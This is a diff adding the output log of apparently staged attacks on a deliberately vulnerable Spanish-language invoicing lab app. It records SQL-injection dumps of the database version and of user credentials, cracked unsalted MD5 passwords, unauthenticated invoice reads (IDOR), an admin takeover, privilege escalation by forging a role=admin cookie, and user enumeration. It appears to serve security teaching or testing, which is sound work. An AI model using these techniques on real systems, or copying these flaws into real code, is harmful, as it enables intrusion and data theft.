@@ -1,0 +1,36 @@
+
+== VULN-06 (A02) Information disclosure: la API refleja la consulta SQL cruda ==
+{"query":"SELECT id, name, kind, price, tax_rate FROM products WHERE name ILIKE '%Web%' ORDER BY name","rows":[{"id":1,"name":"Web hosting","kind":"service","price":120,"tax_rate":13}]}
+
+== VULN-01 (A05) SQL Injection — version, BD y usuario de PostgreSQL ==
+"name":"PostgreSQL 17.12 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit | db=yogur | user=yogur"
+
+== VULN-01 (A05) SQLi — volcado de la tabla users (credenciales + roles) ==
+"name":"Ana Admin <admin@yogur.test> role=admin :: 21232f297a57a5a743894a0e4a801fc3"
+"name":"Carlos Contador <accountant@yogur.test> role=accountant :: 5f4dcc3b5aa765d61d8327deb882cf99"
+"name":"Vera Viewer <viewer@yogur.test> role=viewer :: 4b2a1529867b8d697685b1722ccd0149"
+
+== VULN-04 (A04) Hashes MD5 sin sal — crackeo trivial ==
+  21232f297a57a5a743894a0e4a801fc3 == 21232f297a57a5a743894a0e4a801fc3  (clave: admin)
+  5f4dcc3b5aa765d61d8327deb882cf99 == 5f4dcc3b5aa765d61d8327deb882cf99  (clave: password)
+  4b2a1529867b8d697685b1722ccd0149 == 4b2a1529867b8d697685b1722ccd0149  (clave: viewer)
+
+== VULN-03 (A01) IDOR — lectura de facturas SIN autenticación ==
+  factura 1: "client_name":"Soda La Esquina" "total":237.3 
+  factura 2: "client_name":"Ferreteria El Clavo" "total":203.4 
+  factura 3: "client_name":"Cafe Volcan" "total":135.37 
+  factura 4: "client_name":"Tico Tours" "total":40.12 
+  factura 5: "client_name":"Libreria Central" "total":41.95 
+
+== Toma de control: login como admin (clave crackeada) ==
+"role":"admin"
+"password_hash":"21232f297a57a5a743894a0e4a801fc3"
+  VULN-05 (A07): fíjese que la respuesta de /api/login incluye password_hash
+
+== VULN-02 (A01) Escalada de privilegios: sesión de VIEWER + cookie role=admin ==
+  viewer + role=viewer -> /users : 307
+  viewer + role=admin  -> /users : 200 (200 = ADMIN)
+
+== VULN-05 (A07) Enumeración de usuarios en /api/login ==
+  usuario inexistente: {"error":"No such user"}
+  usuario válido:      {"error":"Wrong password"}
